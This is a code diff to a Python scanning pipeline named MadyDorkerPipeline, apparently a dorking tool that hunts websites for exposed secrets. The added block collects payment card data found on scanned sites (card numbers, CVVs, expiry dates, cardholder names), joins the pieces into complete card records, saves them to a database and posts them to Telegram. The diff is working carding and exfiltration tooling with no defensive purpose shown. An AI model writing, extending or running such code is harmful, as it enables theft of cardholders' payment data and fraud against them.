@@ -3019,11 +3019,85 @@ class MadyDorkerPipeline:
                                 for s in secrets
                             ]
 
+                            # ── v10g: Bundle card-category secrets into full card records ──
+                            # Card numbers, expiry, CVV, and holder names are extracted
+                            # as separate Secret objects. Correlate them here and fire
+                            # report_card_data() so each card posts as a complete record
+                            # (number | expiry | cvv) rather than being silently dropped.
+                            _card_secrets = [s for s in secrets if s.category == "card"]
+                            if _card_secrets:
+                                _pan_types = {
+                                    "visa_pan", "mastercard_pan", "amex_pan",
+                                    "discover_pan", "jcb_pan", "unionpay_pan",
+                                    "diners_pan", "card_json",
+                                }
+                                _pans = [s for s in _card_secrets if s.key_name in _pan_types]
+                                _cvvs = [s for s in _card_secrets if s.key_name == "cvv_exposed"]
+                                _expiries = [s for s in _card_secrets if s.key_name == "card_expiry"]
+                                _holders = [s for s in _card_secrets if s.key_name == "cardholder"]
+
+                                _card_records = []
+                                if _pans:
+                                    for i, pan in enumerate(_pans):
+                                        rec = {
+                                            "type": pan.type,
+                                            "number": pan.value,
+                                        }
+                                        if i < len(_expiries):
+                                            rec["expiry"] = _expiries[i].value
+                                        elif _expiries:
+                                            rec["expiry"] = _expiries[0].value
+                                        if i < len(_cvvs):
+                                            rec["cvv"] = _cvvs[i].value
+                                        elif _cvvs:
+                                            rec["cvv"] = _cvvs[0].value
+                                        if i < len(_holders):
+                                            rec["holder"] = _holders[i].value
+                                        elif _holders:
+                                            rec["holder"] = _holders[0].value
+                                        _card_records.append(rec)
+                                else:
+                                    # No PAN but have CVV/expiry fragments — still report
+                                    rec = {}
+                                    if _cvvs:
+                                        rec["cvv"] = _cvvs[0].value
+                                    if _expiries:
+                                        rec["expiry"] = _expiries[0].value
+                                    if _holders:
+                                        rec["holder"] = _holders[0].value
+                                    if rec:
+                                        _card_records.append(rec)
+
+                                if _card_records:
+                                    # Store in found_cards and DB
+                                    for rec in _card_records:
+                                        self.found_cards.append({"url": url, **rec})
+                                        try:
+                                            self.db.add_secret(
+                                                url, rec.get("type", "card_data"),
+                                                "card_data", rec.get("number", ""),
+                                                "card", 0.80,
+                                            )
+                                        except Exception:
+                                            pass
+                                    # Post to Telegram via report_card_data
+                                    try:
+                                        await self.reporter.report_card_data(url, _card_records)
+                                        logger.info(
+                                            f"💳 Reported {len(_card_records)} card record(s) from {url[:60]}"
+                                        )
+                                    except Exception as _crd_e:
+                                        logger.debug(f"Card report failed: {_crd_e}")
+
                             # Report each secret
                             for secret in secrets:
                                 # Skip suppressed (noise/non-actionable) types
                                 if secret.type in self.config.suppressed_secret_types:
                                     logger.debug(f"Suppressed secret type '{secret.type}' from {url[:50]}")
+                                    continue
+
+                                # v10g: Card-category secrets already bundled+reported above
+                                if secret.category == "card":
                                     continue
 
                                 # v10g: ML pre-send gate — filter before Telegram post
